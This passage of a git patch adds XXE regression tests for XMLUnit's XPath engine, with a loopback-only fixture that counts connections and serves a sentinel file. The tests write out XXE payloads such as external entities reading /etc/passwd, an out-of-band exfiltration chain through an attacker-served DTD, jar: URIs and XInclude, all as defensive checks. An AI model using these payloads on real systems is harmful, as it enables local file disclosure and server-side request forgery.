++                    return new SAXSource(r, new InputSource(new StringReader(xml)));
++                }
++            });
++
++        Map<String, EngineKind> engines = new java.util.LinkedHashMap<String, EngineKind>();
++        engines.put("new JAXPXPathEngine()", new EngineKind() {
++                @Override JAXPXPathEngine create(RecordingXPathFactory recorder) {
++                    return new JAXPXPathEngine();
++                }
++                @Override boolean usesRecorder() {
++                    return false;
++                }
++            });
++        engines.put("new JAXPXPathEngine(callerXPathFactory)", new EngineKind() {
++                @Override JAXPXPathEngine create(RecordingXPathFactory recorder) {
++                    return new JAXPXPathEngine(recorder);
++                }
++                @Override boolean usesRecorder() {
++                    return true;
++                }
++            });
++
++        List<Object[]> data = new ArrayList<Object[]>();
++        for (Map.Entry<String, SourceKind> s : sources.entrySet()) {
++            for (Map.Entry<String, EngineKind> e : engines.entrySet()) {
++                data.add(new Object[] { s.getKey(), e.getKey(), s.getValue(), e.getValue() });
++            }
++        }
++        return data;
++    }
++
++    private final String sourceName;
++    private final String engineName;
++    private final SourceKind sourceKind;
++    private final EngineKind engineKind;
++
++    private RecordingXPathFactory recorder;
++    private JAXPXPathEngine engine;
++
++    /**
++     * Parameterized constructor.
++     * @param sourceName name of the Source route
++     * @param engineName name of the engine constructor
++     * @param sourceKind creates the Source
++     * @param engineKind creates the engine
++     */
++    public JAXPXPathEngineXXETest(String sourceName, String engineName,
++                                  Object sourceKind, Object engineKind) {
++        this.sourceName = sourceName;
++        this.engineName = engineName;
++        this.sourceKind = (SourceKind) sourceKind;
++        this.engineKind = (EngineKind) engineKind;
++    }
++
++    /**
++     * Starts the shared zero-egress fixture.
++     * @throws IOException if the fixture cannot be created
++     */
++    @BeforeClass
++    public static void startFixture() throws IOException {
++        FX.start();
++    }
++
++    /**
++     * Stops the fixture and deletes all temporary documents.
++     */
++    @AfterClass
++    public static void stopFixture() {
++        FX.stop();
++        synchronized (TEMP_DOCS) {
++            for (File f : TEMP_DOCS) {
++                f.delete();
++            }
++            TEMP_DOCS.clear();
++        }
++    }
++
++    /**
++     * Fresh engine and counters for every test.
++     */
++    @Before
++    public void createEngine() {
++        recorder = new RecordingXPathFactory();
++        engine = engineKind.create(recorder);
++        FX.reset();
++    }
++
++    // ---------------------------------------------------------------
++    // external access through the Source entry points
++    // ---------------------------------------------------------------
++
++    /**
++     * External general entity reading the sentinel file.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalGeneralEntityMustNotReadLocalFile() throws Exception {
++        String xml = FILE_ENTITY.replace("file:///etc/passwd", FX.sentinelUri);
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    /**
++     * External general entity reading /etc/passwd.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalGeneralEntityMustNotReadEtcPasswd() throws Exception {
++        String marker = firstLineOfEtcPasswd();
++        assumeTrue(marker != null);
++        assertNotContained(runBoth(FILE_ENTITY, "/foo"), marker);
++    }
++
++    /**
++     * External general entity fetching an http URL from the loopback
++     * listener.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalGeneralEntityMustNotFetchHttp() throws Exception {
++        String xml = HTTP_ENTITY.replace("http://remote.invalid", FX.httpBase);
++        List<Outcome> o = runBoth(xml, "/foo");
++        assertNotContained(o, "REMOTE-SSRF");
++        assertNoExternalAccess(o);
++    }
++
++    /**
++     * External parameter entity in the internal subset, fetched from
++     * the loopback listener.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalParameterEntityMustNotBeFetched() throws Exception {
++        String xml = PARAMETER_ENTITY.replace("http://attacker", FX.httpBase);
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    /**
++     * External parameter entity whose attacker served DTD declares an
++     * entity reading a local file (out-of-band exfiltration chain).
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalParameterEntityMustNotChainToLocalFile() throws Exception {
++        String xml = "<!DOCTYPE foo [<!ENTITY % ext SYSTEM \"" + FX.httpBase
++            + "/evil.dtd\"> %ext;]><foo>&leak;</foo>";
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    /**
++     * External parameter entity pulling a DTD from the local file system.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void localFileParameterEntityMustNotBeLoaded() throws Exception {
++        String xml = "<!DOCTYPE foo [<!ENTITY % ext SYSTEM \"" + FX.localDtdUri
++            + "\"> %ext;]><foo>&leak;</foo>";
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    /**
++     * External DTD subset (DOCTYPE SYSTEM) fetched over http.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void externalDtdSubsetMustNotBeFetched() throws Exception {
++        String xml = "<!DOCTYPE foo SYSTEM \"" + FX.httpBase + "/subset.dtd\"><foo>&leak;</foo>";
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    /**
++     * External entity via the jar: protocol handler.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void jarProtocolEntityMustNotBeResolved() throws Exception {
++        String xml = FILE_ENTITY.replace("file:///etc/passwd", FX.jarEntryUri);
++        assertNoExternalAccess(runBoth(xml, "/foo"));
++    }
++
++    // ---------------------------------------------------------------
++    // XInclude, which must stay off
++    // ---------------------------------------------------------------
++
++    /**
++     * XInclude parse=text of the sentinel file must not be included.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void xincludeMustNotIncludeLocalFile() throws Exception {
++        String xml = XINCLUDE.replace("file:///etc/passwd", FX.sentinelUri);
++        assertNoExternalAccess(runBoth(xml, "/foo"), false);
++    }
++
++    /**
++     * XInclude parse=text of /etc/passwd must not be included.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void xincludeMustNotIncludeEtcPasswd() throws Exception {
++        String marker = firstLineOfEtcPasswd();
++        assumeTrue(marker != null);
++        assertNotContained(runBoth(XINCLUDE, "/foo"), marker);
++    }
++
++    // ---------------------------------------------------------------
++    // documents that must still evaluate
++    // ---------------------------------------------------------------
++
++    /**
++     * A plain document still evaluates, through the caller's XPath when one was supplied.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void plainDocumentStillEvaluates() throws Exception {
++        for (Outcome o : runBoth("<foo>plain</foo>", "/foo")) {
++            assertNull(o + " failed", o.error);
++            assertEquals(o.toString(), "plain", o.text);
++        }
++        if (engineKind.usesRecorder()) {
++            assertTrue("the caller supplied XPath must still be the evaluator",
++                       recorder.evaluateCalls.get() >= 2);
++        }
++    }
++
++    /**
++     * A DOCTYPE with an internal entity is legitimate and keeps expanding.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void internalEntityStillExpands() throws Exception {
++        for (Outcome o : runBoth("<!DOCTYPE foo [<!ENTITY a \"INTERNAL\">]><foo>&a;</foo>", "/foo")) {
++            assertNull(o + " failed", o.error);
++            assertEquals(o.toString(), "INTERNAL", o.text);
++        }
++    }
++
++    /**
++     * An XHTML style document with a PUBLIC DOCTYPE keeps evaluating
++     * (whether or not the DTD is fetched).
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void xhtmlPublicDoctypeStillEvaluates() throws Exception {
++        Map<String, String> m = new HashMap<String, String>();
++        m.put("h", "http://www.w3.org/1999/xhtml");
++        engine.setNamespaceContext(m);
++        String xml = "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \""
++            + FX.httpBase + "/TR/xhtml1/DTD/xhtml1-transitional.dtd\">"
++            + "<html xmlns=\"http://www.w3.org/1999/xhtml\"><head><title>t</title></head>"
++            + "<body><p>hello</p></body></html>";
++        for (Outcome o : runBoth(xml, "/h:html/h:body/h:p")) {
++            assertNull(o + " failed", o.error);
++            assertEquals(o.toString(), "hello", o.text);
++        }
++    }
++
++    /**
++     * Namespace aware queries keep matching prefixed and default namespace documents.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void namespaceAwareQueriesStillMatch() throws Exception {
++        Map<String, String> m = new HashMap<String, String>();
++        m.put("x", "urn:test:1");
++        engine.setNamespaceContext(m);
++        for (Outcome o : runBoth("<n:d xmlns:n='urn:test:1'><n:e>v</n:e></n:d>", "/x:d/x:e")) {
++            assertNull(o + " failed", o.error);
++            assertEquals(o.toString(), "v", o.text);
++        }
++        for (Outcome o : runBoth("<d xmlns='urn:test:1'><e>w</e></d>", "/x:d/x:e")) {
++            assertNull(o + " failed", o.error);
++            assertEquals(o.toString(), "w", o.text);
++        }
++    }
++
++    // ---------------------------------------------------------------
++    // helpers
++    // ---------------------------------------------------------------
++
++    /**
++     * Result of one entry point call.
++     */
++    private final class Outcome {
++        private final String entryPoint;
++        private String text;
++        private XMLUnitException error;
++
++        private Outcome(String entryPoint) {
++            this.entryPoint = entryPoint;
++        }
++
++        @Override
++        public String toString() {
++            return entryPoint + " [" + sourceName + " / " + engineName + "] -> "
++                + (error != null ? "XMLUnitException: " + error.getMessage() : "\"" + text + "\"");
++        }
++    }
++
++    /**
++     * Drives both Source entry points with a fresh Source each.
++     */
++    private List<Outcome> runBoth(String xml, String xPath) throws Exception {
++        List<Outcome> result = new ArrayList<Outcome>();
++
++        Source s1 = sourceKind.create(xml);
++        Outcome ev = new Outcome("evaluate(String, Source)");
++        try {
++            ev.text = engine.evaluate(xPath, s1);
++        } catch (XMLUnitException e) {
++            ev.error = e;
++        }
++        result.add(ev);
++
++        Source s2 = sourceKind.create(xml);
++        Outcome sel = new Outcome("selectNodes(String, Source)");
++        try {
++            StringBuilder sb = new StringBuilder();
++            for (Node n : engine.selectNodes(xPath, s2)) {
++                sb.append(n.getTextContent());
++            }
++            sel.text = sb.toString();
++        } catch (XMLUnitException e) {
++            sel.error = e;
++        }
++        result.add(sel);
++        return result;
++    }
++
++    /**
++     * The security property: no sentinel content, no loopback
++     * connection, and the caller's XPath never handed a raw InputSource.
++     */
++    private void assertNoExternalAccess(List<Outcome> outcomes) {
++        assertNoExternalAccess(outcomes, true);
++    }
++
++    /**
++     * Checks file content and connections only (used for XInclude,
++     * where the caller's XPath receiving an InputSource does not by
++     * itself resolve anything external).
++     */
++    private void assertNoExternalAccess(List<Outcome> outcomes, boolean checkCallerXPath) {
++        List<String> violations = new ArrayList<String>();
++        for (Outcome o : outcomes) {
++            if (o.text != null && o.text.contains(FX.sentinel)) {
++                violations.add("local file content disclosed by " + o);
++            }
++        }
++        if (FX.hits() != 0) {
++            violations.add(FX.hits() + " connection(s) accepted by the loopback listener "
++                           + FX.requests() + " [" + sourceName + " / " + engineName + "]");
++        }
++        if (checkCallerXPath && engineKind.usesRecorder() && recorder.inputSourceCalls.get() != 0) {
++            violations.add("caller supplied XPath was handed a raw InputSource "
++                           + recorder.inputSourceCalls.get() + " time(s) and parsed the document itself");
++        }
++        if (!violations.isEmpty()) {
++            fail("XXE: " + violations);
++        }
++    }
++
++    private void assertNotContained(List<Outcome> outcomes, String marker) {
++        List<String> violations = new ArrayList<String>();
++        for (Outcome o : outcomes) {
++            if (o.text != null && o.text.contains(marker)) {
++                violations.add("external content '" + marker + "' disclosed by " + o);
++            }
++        }
++        if (!violations.isEmpty()) {
++            fail("XXE: " + violations);
++        }
++    }
++
++    private static String firstLineOfEtcPasswd() {
++        File f = new File("/etc/passwd");
++        if (!f.canRead()) {
++            return null;
++        }
++        try {
++            BufferedReader r = new BufferedReader(new InputStreamReader(new FileInputStream(f), "UTF-8"));
++            try {
++                String line;
++                while ((line = r.readLine()) != null) {
++                    if (line.trim().length() > 0) {
++                        return line.trim();
++                    }
++                }
++            } finally {
++                r.close();
++            }
++        } catch (IOException e) {
++            return null;
++        }
++        return null;
++    }
++}
+diff --git a/xmlunit-core/src/test/java/org/xmlunit/xpath/RecordingXPathFactory.java b/xmlunit-core/src/test/java/org/xmlunit/xpath/RecordingXPathFactory.java
+new file mode 100644
+index 0000000..b971328
+--- /dev/null
++++ b/xmlunit-core/src/test/java/org/xmlunit/xpath/RecordingXPathFactory.java
+@@ -0,0 +1,108 @@
++/*
++  This file is licensed to You under the Apache License, Version 2.0
++  (the "License"); you may not use this file except in compliance with
++  the License.  You may obtain a copy of the License at
++
++  http://www.apache.org/licenses/LICENSE-2.0
++
++  Unless required by applicable law or agreed to in writing, software
++  distributed under the License is distributed on an "AS IS" BASIS,
++  WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
++  See the License for the specific language governing permissions and
++  limitations under the License.
++*/
++package org.xmlunit.xpath;
++
++import java.lang.reflect.InvocationHandler;
++import java.lang.reflect.InvocationTargetException;
++import java.lang.reflect.Method;
++import java.lang.reflect.Proxy;
++import java.util.concurrent.atomic.AtomicInteger;
++import javax.xml.xpath.XPath;
++import javax.xml.xpath.XPathExpression;
++import javax.xml.xpath.XPathFactory;
++import javax.xml.xpath.XPathFactoryConfigurationException;
++import javax.xml.xpath.XPathFunctionResolver;
++import javax.xml.xpath.XPathVariableResolver;
++import org.xml.sax.InputSource;
++
++/**
++ * A caller-defined {@link XPathFactory} that delegates to the JAXP
++ * default factory (no XMLUnit configurer applied) and records how the
++ * {@link XPath} objects it creates are used.
++ *
++ * <p>Used to prove that {@link JAXPXPathEngine} never hands the
++ * caller's XPath (or an {@link XPathExpression} compiled from it) a raw
++ * {@link InputSource} it would have to parse itself, while the
++ * caller's XPath still remains the object that evaluates.</p>
++ */
++final class RecordingXPathFactory extends XPathFactory {
++
++    private final XPathFactory delegate = XPathFactory.newInstance();
++
++    /** Number of evaluate calls on produced XPath/XPathExpression objects. */
++    final AtomicInteger evaluateCalls = new AtomicInteger();
++    /** Number of evaluate calls that received a raw InputSource. */
++    final AtomicInteger inputSourceCalls = new AtomicInteger();
++
++    @Override
++    public boolean isObjectModelSupported(String objectModel) {
++        return delegate.isObjectModelSupported(objectModel);
++    }
++
++    @Override
++    public void setFeature(String name, boolean value) throws XPathFactoryConfigurationException {
++        delegate.setFeature(name, value);
++    }
++
++    @Override
++    public boolean getFeature(String name) throws XPathFactoryConfigurationException {
++        return delegate.getFeature(name);
++    }
++
++    @Override
++    public void setXPathVariableResolver(XPathVariableResolver resolver) {
++        delegate.setXPathVariableResolver(resolver);
++    }
++
++    @Override
++    public void setXPathFunctionResolver(XPathFunctionResolver resolver) {
++        delegate.setXPathFunctionResolver(resolver);
++    }
++
++    @Override
++    public XPath newXPath() {
++        return wrap(XPath.class, delegate.newXPath());
++    }
++
++    private <T> T wrap(final Class<T> iface, final T target) {
++        Object p = Proxy.newProxyInstance(RecordingXPathFactory.class.getClassLoader(),
++                                          new Class<?>[] { iface },
++                                          new InvocationHandler() {
++            @Override
++            public Object invoke(Object proxy, Method m, Object[] args) throws Throwable {
++                if ("evaluate".equals(m.getName())) {
++                    evaluateCalls.incrementAndGet();
++                    if (args != null) {
++                        for (Object a : args) {
++                            if (a instanceof InputSource) {
++                                inputSourceCalls.incrementAndGet();
++                            }
++                        }
++                    }
++                }
++                Object result;
++                try {
++                    result = m.invoke(target, args);
++                } catch (InvocationTargetException e) {
++                    throw e.getCause();
++                }
++                if (result instanceof XPathExpression) {
++                    return wrap(XPathExpression.class, (XPathExpression) result);
++                }
++                return result;
++            }
++        });
++        return iface.cast(p);
++    }
++}
+diff --git a/xmlunit-core/src/test/java/org/xmlunit/xpath/XxeFixture.java b/xmlunit-core/src/test/java/org/xmlunit/xpath/XxeFixture.java
+new file mode 100644
+index 0000000..40fdf77
+--- /dev/null
++++ b/xmlunit-core/src/test/java/org/xmlunit/xpath/XxeFixture.java
+@@ -0,0 +1,212 @@
++/*
++  This file is licensed to You under the Apache License, Version 2.0
++  (the "License"); you may not use this file except in compliance with
++  the License.  You may obtain a copy of the License at
++
++  http://www.apache.org/licenses/LICENSE-2.0
++
++  Unless required by applicable law or agreed to in writing, software
++  distributed under the License is distributed on an "AS IS" BASIS,
++  WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
++  See the License for the specific language governing permissions and
++  limitations under the License.
++*/
++package org.xmlunit.xpath;
++
++import java.io.BufferedReader;
++import java.io.File;
++import java.io.FileOutputStream;
++import java.io.IOException;
++import java.io.InputStreamReader;
++import java.io.OutputStream;
++import java.net.InetAddress;
++import java.net.ServerSocket;
++import java.net.Socket;
++import java.net.SocketException;
++import java.util.ArrayList;
++import java.util.Collections;
++import java.util.List;
++import java.util.UUID;
++import java.util.concurrent.atomic.AtomicInteger;
++import java.util.zip.ZipEntry;
++import java.util.zip.ZipOutputStream;
++
++/**
++ * Zero-egress fixture for the XXE regression tests of {@link JAXPXPathEngine}.
++ *
++ * <p>Provides a sentinel file whose content must never show up in an
++ * XPath result, a local DTD file and a jar archive that both point at
++ * the sentinel, and a loopback-only HTTP listener (bound to
++ * 127.0.0.1 on an ephemeral port) that counts every connection it
++ * accepts.  Any accepted connection means a parser fetched an
++ * external resource named by the document.</p>
++ */
++final class XxeFixture {
++
++    /** Unique content of the sentinel file. */
++    final String sentinel = "XXE-SENTINEL-" + UUID.randomUUID();
++
++    private final List<File> files = new ArrayList<File>();
++    private final List<String> requests =
++        Collections.synchronizedList(new ArrayList<String>());
++    private final AtomicInteger hits = new AtomicInteger();
++    private ServerSocket server;
++    private Thread acceptor;
++
++    /** file: URI of the sentinel file. */
++    String sentinelUri;
++    /** file: URI of a local DTD declaring {@code leak} as the sentinel file. */
++    String localDtdUri;
++    /** jar: URI of an archive entry holding the sentinel. */
++    String jarEntryUri;
++    /** http://127.0.0.1:port base URL of the loopback listener. */
++    String httpBase;
++
++    /**
++     * Creates the files and starts the loopback listener.
++     * @throws IOException if any of that fails
++     */
++    void start() throws IOException {
++        File secret = tempFile("xxe-secret", ".txt");
++        write(secret, sentinel);
++        sentinelUri = fileUri(secret);
++
++        File dtd = tempFile("xxe-evil", ".dtd");
++        write(dtd, "<!ENTITY leak SYSTEM \"" + sentinelUri + "\">");
++        localDtdUri = fileUri(dtd);
++
++        File jar = tempFile("xxe-archive", ".zip");
++        ZipOutputStream zos = new ZipOutputStream(new FileOutputStream(jar));
++        try {
++            zos.putNextEntry(new ZipEntry("secret.txt"));
++            zos.write(sentinel.getBytes("UTF-8"));
++            zos.closeEntry();
++        } finally {
++            zos.close();
++        }
++        jarEntryUri = "jar:" + jar.toURI().toString() + "!/secret.txt";
++
++        server = new ServerSocket(0, 50, InetAddress.getByName("127.0.0.1"));
++        httpBase = "http://127.0.0.1:" + server.getLocalPort();
++        acceptor = new Thread(new Runnable() {
++                @Override
++                public void run() {
++                    serve();
++                }
++            }, "xxe-loopback-listener");
++        acceptor.setDaemon(true);
++        acceptor.start();
++    }
++
++    /**
++     * Stops the listener and removes the files.
++     */
++    void stop() {
++        if (server != null) {
++            try {
++                server.close();
++            } catch (IOException ignored) {
++                // nothing to do
++            }
++        }
++        for (File f : files) {
++            f.delete();
++        }
++    }
++
++    /**
++     * Number of connections the loopback listener accepted since the last reset.
++     * @return the count
++     */
++    int hits() {
++        return hits.get();
++    }
++
++    /**
++     * Request lines received since the last reset.
++     * @return the request lines
++     */
++    List<String> requests() {
++        synchronized (requests) {
++            return new ArrayList<String>(requests);
++        }
++    }
++
++    /**
++     * Resets the connection counter.
++     */
++    void reset() {
++        hits.set(0);
++        requests.clear();
++    }
++
++    private void serve() {
++        while (!server.isClosed()) {
++            Socket s;
++            try {
++                s = server.accept();
++            } catch (SocketException closed) {
++                return;
++            } catch (IOException e) {
++                return;
++            }
++            hits.incrementAndGet();
++            try {
++                handle(s);
++            } catch (IOException ignored) {
++                // the counter already recorded the fetch
++            } finally {
++                try {
++                    s.close();
++                } catch (IOException ignored) {
++                    // nothing to do
++                }
++            }
++        }
++    }
++
++    private void handle(Socket s) throws IOException {
++        s.setSoTimeout(5000);
++        BufferedReader in = new BufferedReader(new InputStreamReader(s.getInputStream(), "ISO-8859-1"));
++        String requestLine = in.readLine();
++        requests.add(String.valueOf(requestLine));
++        String line;
++        while ((line = in.readLine()) != null && line.length() > 0) {
++            // drain headers
++        }
++        String body;
++        if (requestLine != null && requestLine.contains(".dtd")) {
++            // an attacker-served DTD that turns the fetch into a file read
++            body = "<!ENTITY leak SYSTEM \"" + sentinelUri + "\">";
++        } else {
++            body = "REMOTE-SSRF-" + sentinel;
++        }
++        byte[] b = body.getBytes("UTF-8");
++        OutputStream out = s.getOutputStream();
++        out.write(("HTTP/1.0 200 OK\r\nContent-Type: application/xml-dtd\r\nContent-Length: "
++                   + b.length + "\r\nConnection: close\r\n\r\n").getBytes("ISO-8859-1"));
++        out.write(b);
++        out.flush();
++    }
++
++    private File tempFile(String prefix, String suffix) throws IOException {
++        File f = File.createTempFile(prefix, suffix);
++        f.deleteOnExit();
++        files.add(f);
++        return f;
++    }
++
++    private static void write(File f, String content) throws IOException {
++        FileOutputStream fos = new FileOutputStream(f);
++        try {
++            fos.write(content.getBytes("UTF-8"));
++        } finally {
++            fos.close();
++        }
++    }
++
++    private static String fileUri(File f) {
++        String p = f.getAbsolutePath();
++        return p.startsWith("/") ? "file://" + p : f.toURI().toString();
++    }
++}
+-- 
+2.56.1
+
